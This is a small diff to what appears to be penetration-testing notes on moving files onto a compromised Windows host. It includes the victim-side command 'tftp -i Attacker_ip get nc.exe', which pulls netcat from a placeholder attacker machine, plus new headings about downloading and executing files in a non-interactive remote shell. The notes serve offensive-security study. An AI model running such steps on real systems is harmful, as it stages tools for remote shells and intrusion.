@@ -10,3 +10,7 @@ In attacker, to install TFTP server in Kali
 
 In victim, to get files from attacker 
 * tftp -i Attacker_ip get nc.exe
+
+## Copy and paste to non-interactive remote shell
+* To copy content of the above file in a non-interactive remote shell 
+* To execute and download a file
